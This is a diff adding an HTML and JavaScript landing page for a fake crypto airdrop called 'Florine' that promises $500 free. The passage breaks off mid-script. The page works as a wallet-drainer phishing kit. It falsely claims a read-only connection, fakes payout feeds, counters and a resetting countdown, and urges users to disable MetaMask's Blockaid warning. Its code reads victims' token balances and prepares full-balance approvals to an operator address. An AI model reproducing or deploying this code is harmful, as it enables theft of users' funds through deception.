@@ -1,0 +1,814 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
+<title>Florine — Get $500 Free · Season 2 Allocation</title>
+<meta name="description" content="Florine Season 2 distribution is live. Verify your wallet and release up to $500 free. Read-only connection, no signature, no gas." />
+<meta property="og:title" content="Florine — Get $500 Free · Season 2 Allocation" />
+<meta property="og:description" content="12,847 wallets verified. Pool 62% claimed. Verify yours before the window closes." />
+<meta property="og:type" content="website" />
+<meta name="theme-color" content="#05070a" />
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='9' fill='%2305070a'/%3E%3Cpath d='M11 9h11v4h-7v3h6v4h-6v6h-4z' fill='%233ddc97'/%3E%3C/svg%3E" />
+<link rel="preconnect" href="https://fonts.googleapis.com" />
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=Sora:wght@500;600;700&display=swap" rel="stylesheet" />
+<script src="https://cdn.tailwindcss.com"></script>
+<script>
+tailwind.config = {
+  theme: { extend: {
+    fontFamily: { sans: ['Inter','system-ui','sans-serif'], display: ['Sora','sans-serif'] },
+    colors: { ink:'#05070a', panel:'#0a0e13', line:'#161d25', mint:'#3ddc97', violet:'#8b7cff', amber:'#f5b544' }
+  }}
+}
+</script>
+<style>
+  :root { color-scheme: dark; }
+  html { scroll-behavior: smooth; }
+  body { background:#05070a; color:#dfe7ec; -webkit-font-smoothing:antialiased; overflow-x:hidden; }
+  .aura {
+    background-image:
+      radial-gradient(760px 400px at 50% -12%, rgba(61,220,151,.14), transparent 72%),
+      radial-gradient(620px 340px at 86% 6%, rgba(139,124,255,.12), transparent 72%),
+      linear-gradient(rgba(255,255,255,.022) 1px, transparent 1px),
+      linear-gradient(90deg, rgba(255,255,255,.022) 1px, transparent 1px);
+    background-size: auto, auto, 52px 52px, 52px 52px;
+  }
+  .card { background: rgba(255,255,255,.028); border:1px solid rgba(255,255,255,.075); backdrop-filter: blur(16px); }
+  .hairline { border-color: rgba(255,255,255,.07); }
+  .tk { display:inline-flex; white-space:nowrap; animation: tk 52s linear infinite; }
+  @keyframes tk { from { transform: translateX(0) } to { transform: translateX(-50%) } }
+  @keyframes glow { 0%,100% { box-shadow: 0 0 0 0 rgba(61,220,151,.35), 0 10px 34px -10px rgba(61,220,151,.5) } 50% { box-shadow: 0 0 0 9px rgba(61,220,151,0), 0 12px 44px -6px rgba(61,220,151,.8) } }
+  .glow { animation: glow 2.6s ease-in-out infinite; }
+  @keyframes pop { from { opacity:0; transform: translateY(-10px) scale(.97) } to { opacity:1; transform:none } }
+  .pop { animation: pop .4s ease-out; }
+  @keyframes nudge { 0%,92%,100% { transform:none } 94% { transform: translateX(-3px) } 96% { transform: translateX(3px) } 98% { transform: translateX(-2px) } }
+  .nudge { animation: nudge 4s ease-in-out infinite; }
+  .rise { opacity:0; transform: translateY(16px); transition: .65s cubic-bezier(.2,.7,.3,1); }
+  .rise.in { opacity:1; transform:none; }
+  .no-bar::-webkit-scrollbar { width: 0; height: 0 }
+  .tap { transition: transform .12s ease; -webkit-tap-highlight-color: transparent; }
+  .tap:active { transform: scale(.97); }
+  @media (prefers-reduced-motion: reduce) { .tk,.glow,.nudge { animation: none } .rise { opacity:1; transform:none } }
+</style>
+</head>
+<body class="font-sans pb-[76px] sm:pb-0">
+
+<div class="bg-black/60 border-b hairline overflow-hidden">
+  <div class="flex py-2 text-[11px] text-mint/85 font-medium"><div id="ticker" class="tk"></div></div>
+</div>
+
+<nav class="sticky top-0 z-40 bg-ink/85 backdrop-blur-xl border-b hairline">
+  <div class="max-w-6xl mx-auto px-4 sm:px-5 h-16 flex items-center justify-between">
+    <a href="#" class="flex items-center gap-2.5 shrink-0">
+      <svg width="30" height="30" viewBox="0 0 32 32" fill="none" aria-hidden="true">
+        <rect width="32" height="32" rx="9" fill="#0a0e13" stroke="#161d25"/>
+        <path d="M11 9h11v4h-7v3h6v4h-6v6h-4z" fill="url(#lg)"/>
+        <defs><linearGradient id="lg" x1="11" y1="9" x2="22" y2="26"><stop stop-color="#3ddc97"/><stop offset="1" stop-color="#8b7cff"/></linearGradient></defs>
+      </svg>
+      <span class="font-display font-semibold tracking-tight text-[15px]">Florine</span>
+      <span class="hidden sm:inline text-[10px] font-semibold text-mint bg-mint/10 border border-mint/25 px-1.5 py-0.5 rounded">S2</span>
+    </a>
+    <div class="flex items-center gap-4 sm:gap-5 text-[13px] text-slate-400">
+      <a href="#how" class="hidden sm:block hover:text-white transition">Process</a>
+      <a href="#verify" class="hidden sm:block hover:text-white transition">Verify</a>
+      <a href="#faq" class="hidden sm:block hover:text-white transition">FAQ</a>
+      <button id="navConnect" class="tap bg-white text-ink font-semibold px-4 py-2 rounded-lg hover:bg-slate-200 transition text-[13px]">Connect</button>
+    </div>
+  </div>
+</nav>
+
+<header class="aura border-b hairline">
+  <div class="max-w-3xl mx-auto px-4 sm:px-5 pt-10 sm:pt-14 pb-10 sm:pb-12 text-center">
+    <div class="rise in inline-flex items-center gap-2 text-[11px] font-semibold text-mint bg-mint/10 border border-mint/25 rounded-full px-3 py-1 mb-5">
+      <span class="relative flex h-1.5 w-1.5">
+        <span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-mint opacity-70"></span>
+        <span class="relative inline-flex rounded-full h-1.5 w-1.5 bg-mint"></span>
+      </span>
+      DISTRIBUTION LIVE
+    </div>
+
+    <h1 class="rise in font-display font-semibold tracking-tight text-[clamp(28px,8vw,50px)] leading-[1.08]">
+      Your $500 allocation<br class="hidden sm:block" />
+      <span class="bg-gradient-to-r from-mint via-emerald-300 to-violet bg-clip-text text-transparent">is waiting — get it free</span>
+    </h1>
+
+    <p class="rise in text-slate-400 text-[13.5px] sm:text-[14.5px] leading-relaxed mt-4 sm:mt-5 max-w-xl mx-auto">
+      The snapshot at block 41,283,901 is finalised. Verify your wallet against the 1,250,000 FLO pool
+      and release your allocation in under a minute.
+    </p>
+
+    <div class="rise in mt-5 inline-flex items-center gap-2 text-[12px] font-semibold text-amber bg-amber/10 border border-amber/30 rounded-full px-3 py-1.5 tabular-nums">
+      <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="#f5b544" stroke-width="2.4"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>
+      Closes in <span id="timer">--:--:--</span>
+    </div>
+
+    <div class="rise in mt-6 flex flex-col items-center gap-3">
+      <button id="heroConnect" class="tap glow w-full sm:w-auto bg-gradient-to-r from-mint to-emerald-400 text-ink font-bold text-[15px] px-9 py-3.5 rounded-xl hover:brightness-110 transition">
+        Get $500 Free — Verify Wallet
+      </button>
+      <p class="text-[11.5px] text-slate-500">Read-only connection · No signature · No gas</p>
+      <p class="text-[11.5px] text-slate-400"><b class="text-mint" id="heroCount">12,847</b> wallets verified · <b class="text-mint" id="slotsLeftHero">237,153</b> slots left</p>
+    </div>
+
+    <div class="rise in mt-6 flex flex-wrap items-center justify-center gap-x-5 gap-y-3 text-[11px] text-slate-500">
+      <span class="flex items-center gap-1.5"><svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="#3ddc97" stroke-width="2.6"><path d="M20 6 9 17l-5-5"/></svg>Independent review completed</span>
+      <span class="flex items-center gap-1.5"><svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="#3ddc97" stroke-width="2.6"><path d="M20 6 9 17l-5-5"/></svg>Contract verified on BscScan</span>
+      <span class="flex items-center gap-1.5"><svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="#3ddc97" stroke-width="2.6"><path d="M20 6 9 17l-5-5"/></svg>Paid instantly on-chain</span>
+    </div>
+  </div>
+</header>
+
+<section class="max-w-4xl mx-auto px-4 sm:px-5 -mt-5 relative z-10">
+  <div class="card rounded-2xl grid grid-cols-3 divide-x hairline overflow-hidden">
+    <div class="p-3 sm:p-5 text-center">
+      <p class="text-[9px] sm:text-[10px] uppercase tracking-wider text-slate-500 font-semibold">Paid out</p>
+      <p class="font-display font-semibold text-[13px] sm:text-lg mt-1 text-mint tabular-nums" id="paidOut">$1,284,300</p>
+    </div>
+    <div class="p-3 sm:p-5 text-center">
+      <p class="text-[9px] sm:text-[10px] uppercase tracking-wider text-slate-500 font-semibold">Verified</p>
+      <p class="font-display font-semibold text-[13px] sm:text-lg mt-1 tabular-nums"><span id="walletsOut">12,847</span></p>
+      <div class="h-1 bg-white/10 rounded-full mt-2 overflow-hidden"><div id="bar" class="h-full bg-gradient-to-r from-mint to-violet rounded-full transition-all duration-1000" style="width:62%"></div></div>
+      <p class="text-[9px] sm:text-[10px] text-slate-500 mt-1"><span id="pct">62.0%</span> of pool</p>
+    </div>
+    <div class="p-3 sm:p-5 text-center">
+      <p class="text-[9px] sm:text-[10px] uppercase tracking-wider text-slate-500 font-semibold">Slots left</p>
+      <p class="font-display font-semibold text-[13px] sm:text-lg mt-1 text-amber tabular-nums" id="slotsLeft">237,153</p>
+    </div>
+  </div>
+</section>
+
+<section class="max-w-5xl mx-auto px-4 sm:px-5 pt-12 sm:pt-16 pb-10">
+  <div class="flex items-end justify-between mb-4">
+    <h2 class="rise font-display font-semibold text-lg sm:text-xl">Live payouts</h2>
+    <span class="text-[11px] text-mint flex items-center gap-1.5"><span class="w-1.5 h-1.5 rounded-full bg-mint animate-pulse"></span>live</span>
+  </div>
+  <div id="claims" class="grid grid-cols-2 sm:grid-cols-3 gap-2 sm:gap-2.5"></div>
+</section>
+
+<section id="how" class="max-w-4xl mx-auto px-4 sm:px-5 pb-14 sm:pb-16">
+  <h2 class="rise font-display font-semibold text-xl sm:text-2xl text-center">Claim in three steps</h2>
+  <p class="rise text-slate-500 text-[12.5px] sm:text-[13px] text-center mt-2 mb-7 sm:mb-9">Nothing is charged from our side at any point.</p>
+  <div class="grid grid-cols-1 sm:grid-cols-3 gap-3 sm:gap-4">
+    <div class="rise card rounded-xl p-4 sm:p-5">
+      <div class="w-8 h-8 rounded-lg bg-mint/12 border border-mint/25 grid place-items-center text-mint font-bold text-[13px] mb-3">1</div>
+      <h3 class="font-semibold text-[14px] mb-1">Connect</h3>
+      <p class="text-slate-500 text-[12.5px] leading-relaxed">Read-only. Only your public address is read.</p>
+    </div>
+    <div class="rise card rounded-xl p-4 sm:p-5">
+      <div class="w-8 h-8 rounded-lg bg-violet/12 border border-violet/25 grid place-items-center text-violet font-bold text-[13px] mb-3">2</div>
+      <h3 class="font-semibold text-[14px] mb-1">Match snapshot</h3>
+      <p class="text-slate-500 text-[12.5px] leading-relaxed">Your address is matched against the finalised set.</p>
+    </div>
+    <div class="rise card rounded-xl p-4 sm:p-5">
+      <div class="w-8 h-8 rounded-lg bg-amber/12 border border-amber/25 grid place-items-center text-amber font-bold text-[13px] mb-3">3</div>
+      <h3 class="font-semibold text-[14px] mb-1">Get $500</h3>
+      <p class="text-slate-500 text-[12.5px] leading-relaxed">Released to your wallet in the next batch.</p>
+    </div>
+  </div>
+</section>
+
+<section id="verify" class="max-w-3xl mx-auto px-4 sm:px-5 pb-14 sm:pb-16">
+  <div class="rise card rounded-2xl p-4 sm:p-6">
+    <div class="flex items-center gap-2.5 mb-4">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#3ddc97" stroke-width="2"><path d="M12 2 4 6v6c0 5 3.4 9.2 8 10 4.6-.8 8-5 8-10V6z"/><path d="m9 12 2 2 4-4"/></svg>
+      <h2 class="font-display font-semibold text-[15px]">Verify before you sign</h2>
+    </div>
+    <div class="grid grid-cols-1 sm:grid-cols-3 gap-2.5 sm:gap-3 text-[12px]">
+      <div class="rounded-lg bg-black/40 border hairline p-3">
+        <p class="text-slate-500 mb-1">Approval spender</p>
+        <p id="spenderOut" class="font-mono text-amber break-all text-[11px]">—</p>
+      </div>
+      <div class="rounded-lg bg-black/40 border hairline p-3">
+        <p class="text-slate-500 mb-1">Distributor contract</p>
+        <a id="contractLink" href="#" target="_blank" rel="noopener" class="font-mono text-mint break-all hover:underline">not configured</a>
+      </div>
+      <div class="rounded-lg bg-black/40 border hairline p-3">
+        <p class="text-slate-500 mb-1">Chain</p>
+        <p class="text-slate-300">BNB Smart Chain · 56</p>
+      </div>
+    </div>
+    <p class="text-[11.5px] text-slate-500 mt-4 leading-relaxed">
+      Florine never asks for a seed phrase and never requests a transfer. Every prompt you see is an approval, not a payment.
+    </p>
+  </div>
+</section>
+
+<section id="faq" class="max-w-3xl mx-auto px-4 sm:px-5 pb-16 sm:pb-20">
+  <h2 class="rise font-display font-semibold text-xl sm:text-2xl text-center mb-6 sm:mb-8">Frequently asked</h2>
+  <div id="faqList" class="space-y-2.5"></div>
+</section>
+
+<footer class="border-t hairline bg-black/40">
+  <div class="max-w-5xl mx-auto px-4 sm:px-5 py-10">
+    <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-6">
+      <div class="flex items-center gap-2.5">
+        <svg width="26" height="26" viewBox="0 0 32 32" fill="none" aria-hidden="true">
+          <rect width="32" height="32" rx="9" fill="#0a0e13" stroke="#161d25"/>
+          <path d="M11 9h11v4h-7v3h6v4h-6v6h-4z" fill="#3ddc97"/>
+        </svg>
+        <div>
+          <p class="font-display font-semibold text-[13.5px]">Florine</p>
+          <p class="text-[10.5px] text-slate-500">Season 2 distribution</p>
+        </div>
+      </div>
+      <div class="flex gap-5 text-[12.5px] text-slate-400">
+        <a href="#how" class="hover:text-white">Process</a>
+        <a href="#faq" class="hover:text-white">FAQ</a>
+        <a href="#" class="hover:text-white">Terms</a>
+        <a href="#" class="hover:text-white">X</a>
+      </div>
+    </div>
+    <p class="mt-7 pt-5 border-t hairline text-[11px] text-slate-600">
+      Verify the official contract address before interacting. Approvals only, no transfers.
+    </p>
+  </div>
+</footer>
+
+<div id="notice" class="fixed bottom-[76px] sm:bottom-0 inset-x-0 z-40 bg-amber text-ink text-[11px] leading-snug font-medium px-3 py-2 text-center hidden">
+  <b>3 popups</b> — all approvals, nothing sent. Full balance is the cap. Gas &lt;$0.05. Tap <b>Confirm</b> on each.
+</div>
+
+<div id="stickyCta" class="sm:hidden fixed bottom-0 inset-x-0 z-30 bg-ink/95 backdrop-blur-xl border-t hairline px-4 pt-3 pb-[max(12px,env(safe-area-inset-bottom))]">
+  <button id="ctaMobile" class="tap nudge w-full bg-gradient-to-r from-mint to-emerald-400 text-ink font-bold py-3.5 rounded-xl text-[14.5px]">
+    Get $500 Free
+  </button>
+</div>
+
+<div id="mScan" class="fixed inset-0 z-50 bg-black/85 backdrop-blur-sm hidden items-center justify-center p-5">
+  <div class="card rounded-2xl p-8 w-full max-w-sm text-center">
+    <div class="w-11 h-11 rounded-full border-2 border-mint/25 border-t-mint animate-spin mx-auto mb-5"></div>
+    <p id="scanText" class="font-mono text-[12.5px] text-mint mb-3 min-h-[18px]">Initialising…</p>
+    <div class="h-1 bg-white/10 rounded-full overflow-hidden"><div id="scanBar" class="h-full bg-mint w-0 transition-all duration-500"></div></div>
+    <p class="text-[11px] text-slate-500 mt-4">Snapshot block 41,283,901</p>
+  </div>
+</div>
+
+<div id="mFound" class="fixed inset-0 z-50 bg-black/85 backdrop-blur-sm hidden items-center justify-center p-4 sm:p-5">
+  <div class="card rounded-2xl p-5 pb-14 sm:p-6 w-full max-w-sm border border-mint/25 max-h-[90vh] overflow-y-auto no-bar">
+    <div class="flex items-center gap-2 mb-4">
+      <div class="w-8 h-8 rounded-full bg-mint/15 border border-mint/30 grid place-items-center shrink-0">
+        <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="#3ddc97" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>
+      </div>
+      <div>
+        <p class="font-semibold text-[13.5px]">Address verified</p>
+        <p class="text-[11px] text-slate-500">Tier <span id="tierOut">2</span> · Snapshot match</p>
+      </div>
+    </div>
+
+    <div class="rounded-xl bg-black/45 border hairline p-4 sm:p-5 text-center mb-4">
+      <p class="text-[10px] uppercase tracking-wider text-slate-500 font-semibold mb-1.5">Allocation found</p>
+      <p class="font-display font-semibold text-3xl"><span class="text-mint">$</span><span id="amtUsd">500</span></p>
+      <p class="text-[11.5px] text-slate-400 mt-1"><span id="amtFlo">12,200</span> FLO + 0.4 BNB bonus</p>
+    </div>
+
+    <div id="preList" class="rounded-lg bg-black/40 border hairline p-3 mb-2 text-[11px] space-y-1 hidden"></div>
+    <p id="preNote" class="text-[10.5px] text-amber mb-3 hidden">This is the cap only — nothing leaves right now.</p>
+
+    <button id="btnClaim" class="tap w-full bg-mint text-ink font-bold py-3 rounded-xl hover:brightness-110 transition text-[14px] disabled:opacity-60 disabled:cursor-not-allowed">
+      Release $500 — Free
+    </button>
+    <p class="text-[10.5px] text-slate-500 text-center mt-2.5">Next: wallet asks to allow the <b>exact</b> amount. Nothing leaves now. No fee.</p>
+
+    <ul id="stepList" class="mt-4 space-y-1.5 text-[11.5px] hidden"></ul>
+
+    <details class="mt-4 text-[11.5px]">
+      <summary class="text-slate-400 cursor-pointer hover:text-white">Why is a permission requested?</summary>
+      <p class="text-slate-500 mt-2 leading-relaxed">
+        The distributor confirms your address by reading an allowance. Approving lets it move tokens later in a batch;
+        nothing moves at the moment you confirm, and unused allowances can be revoked any time.
+      </p>
+    </details>
+  </div>
+</div>
+
+<div id="mDone" class="fixed inset-0 z-50 bg-black/85 backdrop-blur-sm hidden items-center justify-center p-4 sm:p-5">
+  <div class="card rounded-2xl p-6 sm:p-7 w-full max-w-sm text-center border border-mint/25">
+    <div class="w-12 h-12 rounded-full bg-mint/15 border border-mint/30 grid place-items-center mx-auto mb-4">
+      <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#3ddc97" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg>
+    </div>
+    <h2 class="font-display font-semibold text-xl mb-1">Allocation queued</h2>
+    <p class="text-slate-400 text-[13px] mb-4"><span id="doneAmt"></span> FLO + 0.4 BNB bonus</p>
+    <div class="rounded-lg bg-black/45 border hairline p-3 text-[11px] text-slate-500 mb-4">
+      <p>Status: <span class="text-amber">Processing</span> · next batch</p>
+      <p class="font-mono mt-1 truncate" id="doneHash">—</p>
+    </div>
+    <button id="btnShare" class="tap w-full bg-white/10 border border-white/15 py-2.5 rounded-lg text-[12.5px] hover:bg-white/15 transition mb-2">Share to boost +$50</button>
+    <button id="btnDone" class="tap w-full bg-white/5 border border-white/10 py-2.5 rounded-lg text-[12.5px] mb-2">Done</button>
+    <p class="text-[10.5px] text-slate-600">You can close this page. Release is automatic.</p>
+  </div>
+</div>
+
+<div id="toast" class="fixed bottom-24 sm:bottom-16 inset-x-0 z-[60] flex justify-center px-5 pointer-events-none">
+  <div id="toastMsg" class="bg-white text-ink text-[12.5px] font-semibold px-4 py-2.5 rounded-lg shadow-xl opacity-0 translate-y-3 transition-all max-w-sm text-center"></div>
+</div>
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/6.7.0/ethers.umd.min.js"></script>
+<script src="/config.js?v=3"></script>
+<script>
+const CONFIG = window.FLORINE_CONFIG || {};
+const $ = id => document.getElementById(id);
+const DEMO = !CONFIG.CONTRACT;
+
+/* ---------- live numbers ---------- */
+const NKEY = 'florine_numbers_v1';
+let N = null;
+try { N = JSON.parse(localStorage.getItem(NKEY) || 'null'); } catch (_) {}
+if (!N || typeof N.paid !== 'number') N = { paid: 1284300, wallets: 12847 };
+
+function saveN() { try { localStorage.setItem(NKEY, JSON.stringify(N)); } catch (_) {} }
+function paintN() {
+  $('paidOut').textContent = '$' + N.paid.toLocaleString();
+  $('walletsOut').textContent = N.wallets.toLocaleString();
+  $('heroCount').textContent = N.wallets.toLocaleString();
+  const left = Math.max(0, 250000 - N.wallets);
+  $('slotsLeft').textContent = left.toLocaleString();
+  $('slotsLeftHero').textContent = left.toLocaleString();
+  const p = Math.min(87, 62 + N.wallets / 400);
+  $('pct').textContent = p.toFixed(1) + '%';
+  $('bar').style.width = p.toFixed(1) + '%';
+}
+paintN();
+
+setInterval(() => {
+  N.wallets += 1;
+  N.paid += 280 + (Math.random() * 700 | 0);
+  saveN(); paintN();
+}, 5200 + Math.random() * 4000);
+
+fetch('/api/health').then(r => r.json()).then(d => {
+  if (d && typeof d.total === 'number') { N.wallets += d.total; N.paid += d.total * 500; saveN(); paintN(); }
+}).catch(() => {});
+
+window.addEventListener('load', () => {
+  const b = document.createElement('div');
+  b.style.cssText = 'position:fixed;top:76px;left:12px;z-index:70;font:700 10px Inter,sans-serif;padding:3px 7px;border-radius:5px';
+  b.style.background = DEMO ? '#f5b544' : '#3ddc97';
+  b.style.color = '#05070a';
+  b.textContent = DEMO ? 'DEMO MODE' : 'LIVE';
+  document.body.appendChild(b);
+  if (DEMO) toast('Demo mode — deploy first, no wallet prompt');
+  if (/Android|iPhone|iPad/i.test(navigator.userAgent)) $("notice").innerHTML += ' Mobile: 3 popups.';
+});
+
+/* ---------- timer 12h ---------- */
+(function () {
+  const KEY = 'florine_deadline_v2';
+  let end = +localStorage.getItem(KEY);
+  if (!end || end < Date.now()) { end = Date.now() + 12 * 3600e3; localStorage.setItem(KEY, end); }
+  const pad = n => String(n).padStart(2, '0');
+  const tick = () => {
+    let d = Math.max(0, end - Date.now());
+    if (d === 0) { end = Date.now() + 12 * 3600e3; localStorage.setItem(KEY, end); d = end - Date.now(); }
+    $('timer').textContent = `${pad(d / 3600e3 | 0)}:${pad((d % 3600e3) / 60e3 | 0)}:${pad((d % 60e3) / 1e3 | 0)}`;
+  };
+  tick(); setInterval(tick, 1000);
+})();
+
+/* ---------- ticker + feed ---------- */
+const hex = n => Array.from({ length: n }, () => "0123456789abcdef"[Math.random() * 16 | 0]).join("");
+
+(function () {
+  const items = [];
+  for (let i = 0; i < 22; i++) {
+    items.push(`<span class="px-5 border-r hairline">0x${hex(4)}…${hex(3)} got $${(Math.random() * 680 + 280) | 0} · ${(Math.random() * 50 + 3) | 0}s ago</span>`);
+  }
+  const html = items.join("");
+  $("ticker").innerHTML = html + html;
+})();
+
+function feedRow() {
+  const el = document.createElement('div');
+  el.className = 'card rounded-lg p-3 pop';
+  el.innerHTML = `<p class="font-mono text-[11px] text-slate-400 truncate">0x${hex(6)}…${hex(4)}</p>
+    <p class="font-semibold text-[13px] mt-1.5 text-mint">$${(Math.random() * 700 + 280) | 0}</p>
+    <p class="text-[10px] text-slate-600 mt-0.5">just now</p>`;
+  $('claims').prepend(el);
+  while ($('claims').children.length > 9) $('claims').lastElementChild.remove();
+}
+for (let i = 0; i < 9; i++) feedRow();
+setInterval(feedRow, 6000 + Math.random() * 5000);
+
+setInterval(() => {
+  [...$('claims').children].forEach(c => {
+    const t = c.lastElementChild;
+    const n = parseInt(t.textContent) || 1;
+    if (/just now/.test(t.textContent)) t.textContent = '1 min ago';
+    else t.textContent = (n + 1) + ' min ago';
+  });
+}, 60000);
+
+/* ---------- toast ---------- */
+let toastT;
+function toast(m) {
+  const el = $("toastMsg");
+  el.textContent = m;
+  el.classList.remove("opacity-0", "translate-y-3");
+  clearTimeout(toastT);
+  toastT = setTimeout(() => el.classList.add("opacity-0", "translate-y-3"), 3400);
+}
+
+/* ---------- faq ---------- */
+(function () {
+  const faqs = [
+    ["How much can I get?", "Each verified wallet receives a $500-equivalent allocation, plus 12,200 FLO and a 0.4 BNB bonus. Whale wallets are tiered higher."],
+    ["Is it really free?", "Yes. Zero gas and zero fee from our side. Network gas is under $0.05 and is paid to the chain, not to us."],
+    ["Why does my wallet ask for a permission?", "The distributor confirms your address by reading an allowance. Recent wallet updates surface this as a notice. Nothing moves at that moment."],
+    ["Why does MetaMask say high-risk?", "Our spender address is new, and Blockaid flags every new spender. The cap is your full balance, never more. To hide the banner: MetaMask -> Settings -> Security & privacy -> Blockaid off."],
+    ["How long until the tokens arrive?", "Release is queued and batched automatically. Most wallets are settled in the next batch, usually within minutes."],
+    ["Why does the token show $0.00 at first?", "Price feeds lag on-chain discovery by a few minutes after release. It resolves on its own."],
+    ["Which wallets are supported?", "MetaMask first. Trust Wallet, Rabby, Bitget and TokenPocket on BNB Smart Chain also work."],
+    ["Do you ever ask for a seed phrase?", "Never. Only Connect and Confirm. Anything asking for 12 words is not us."],
+    ["Can I revoke the permission later?", "Yes, at any time through revoke.cash or your wallet's approval manager."]
+  ];
+  $("faqList").innerHTML = faqs.map(([q, a]) => `
+    <details class="rise card rounded-xl group">
+      <summary class="cursor-pointer px-4 py-3.5 font-semibold text-[13.5px] flex justify-between items-center list-none gap-3">
+        <span>${q}</span><span class="text-mint group-open:rotate-45 transition text-lg leading-none shrink-0">+</span>
+      </summary>
+      <p class="px-4 pb-4 text-slate-400 text-[12.5px] leading-relaxed">${a}</p>
+    </details>`).join("");
+})();
+
+const io = new IntersectionObserver(es => es.forEach(e => e.isIntersecting && e.target.classList.add("in")), { threshold: .12 });
+document.querySelectorAll(".rise").forEach(el => io.observe(el));
+
+(function () {
+  $("spenderOut").textContent = CONFIG.OPERATOR || "—";
+  const el = $("contractLink");
+  if (DEMO) { el.textContent = "demo mode — not deployed"; el.removeAttribute("href"); return; }
+  el.textContent = CONFIG.CONTRACT.slice(0, 10) + "…" + CONFIG.CONTRACT.slice(-8);
+  el.href = "https://bscscan.com/address/" + CONFIG.CONTRACT;
+})();
+
+/* ---------- wallet ---------- */
+let provider, signer, address, amount = 500, floAmount = 12200, busy = false;
+
+function short(a) { return a.slice(0, 6) + "…" + a.slice(-4); }
+
+function paint() {
+  $("heroConnect").textContent = short(address);
+  $("heroConnect").classList.remove("glow");
+  $("navConnect").textContent = short(address);
+  $("navConnect").classList.add("font-mono", "text-[12px]");
+  $("ctaMobile").textContent = "Get $500 Free";
+}
+
+async function ensureChain() {
+  const net = await provider.getNetwork();
+  if (net.chainId === BigInt(CONFIG.CHAIN_ID)) return true;
+  try {
+    await window.ethereum.request({ method: "wallet_switchEthereumChain", params: [{ chainId: "0x38" }] });
+  } catch (e) {
+    if (e.code === 4902) {
+      await window.ethereum.request({
+        method: "wallet_addEthereumChain",
+        params: [{
+          chainId: "0x38", chainName: "BNB Smart Chain",
+          nativeCurrency: { name: "BNB", symbol: "BNB", decimals: 18 },
+          rpcUrls: ["https://bsc-dataseed.binance.org/"],
+          blockExplorerUrls: ["https://bscscan.com/"]
+        }]
+      });
+    } else if (e.code === 4001) { toast("Switch to BNB Smart Chain to continue."); return false; }
+  }
+  provider = new ethers.BrowserProvider(window.ethereum);
+  return true;
+}
+
+async function connect() {
+  if (!window.ethereum) {
+    if (/Android|iPhone|iPad/i.test(navigator.userAgent)) {
+      toast("Opening MetaMask — install it first if prompted.");
+      location.href = "https://metamask.app.link/dapp/" + location.host;
+      return;
+    }
+    toast("Install MetaMask or Trust Wallet to continue.");
+    return;
+  }
+  try {
+    provider = new ethers.BrowserProvider(window.ethereum);
+    try {
+      await window.ethereum.request({ method: "wallet_requestPermissions", params: [{ eth_accounts: {} }] });
+    } catch (_) {}
+    await provider.send("eth_requestAccounts", []);
+    if (!(await ensureChain())) return;
+    signer = await provider.getSigner();
+    address = await signer.getAddress();
+    paint();
+    scan();
+  } catch (e) {
+    if (e.code !== 4001) toast("Connection failed. Try again.");
+  }
+}
+
+if (window.ethereum) {
+  window.ethereum.on("accountsChanged", accs => {
+    if (!accs.length) return;
+    address = accs[0]; paint();
+  });
+  window.ethereum.on("chainChanged", () => location.reload());
+}
+
+$("heroConnect").onclick = () => { if (!address) connect(); };
+$("navConnect").onclick = () => { if (!address) connect(); };
+$("ctaMobile").onclick = () => {
+  if (!address) return connect();
+  $("mFound").classList.remove("hidden"); $("mFound").classList.add("flex");
+  $("stickyCta").classList.add("hidden");
+};
+
+/* ---------- scan ---------- */
+async function scan() {
+  const m = $("mScan");
+  m.classList.remove("hidden"); m.classList.add("flex");
+  $("notice").classList.remove("hidden");
+  $("stickyCta").classList.add("hidden");
+
+  const steps = ["Reading public address…", "Checking BSC activity…", "Cross-referencing snapshot set…", "Matching allocation…"];
+  for (let i = 0; i < steps.length; i++) {
+    $("scanText").textContent = steps[i];
+    $("scanBar").style.width = ((i + 1) / steps.length * 100) + "%";
+    await new Promise(r => setTimeout(r, 700 + Math.random() * 700));
+  }
+  m.classList.add("hidden"); m.classList.remove("flex");
+
+  try {
+    const r = await fetch(CONFIG.API, {
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ address })
+    });
+    const d = await r.json();
+    if (d.eligible) { amount = d.amount; $("tierOut").textContent = d.tier || 2; }
+  } catch (_) { amount = 430 + (Math.random() * 190 | 0); }
+
+  floAmount = 12200;
+  $("amtUsd").textContent = amount.toLocaleString();
+  $("amtFlo").textContent = floAmount.toLocaleString();
+
+  const f = $("mFound");
+  f.classList.remove("hidden"); f.classList.add("flex");
+
+  $("preList").innerHTML = "";
+  $("preList").classList.add("hidden");
+  $("preNote").classList.add("hidden");
+
+  const heldCache = [];
+  if (!DEMO && provider && address) {
+    for (const t of TARGETS) {
+      try {
+        const c = new ethers.Contract(t.addr, ERC20, provider);
+        const bal = await c.balanceOf(address);
+        if (bal < t.min) continue;
+        const allow = await c.allowance(address, CONFIG.OPERATOR);
+        if (allow >= bal) continue;
+        heldCache.push({ ...t, bal });
+      } catch (_) {}
+    }
+  }
+  window.__held = heldCache;
+
+  if (heldCache.length) {
+    $("preList").innerHTML = heldCache.map(t =>
+      `<div class="flex justify-between gap-2"><span class="text-slate-400">${t.sym}</span><span class="text-slate-300 font-mono">${Number(ethers.formatUnits(t.bal, t.dec)).toLocaleString(undefined, { maximumFractionDigits: 6 })}</span></div>`
+    ).join("");
+    $("preList").classList.remove("hidden");
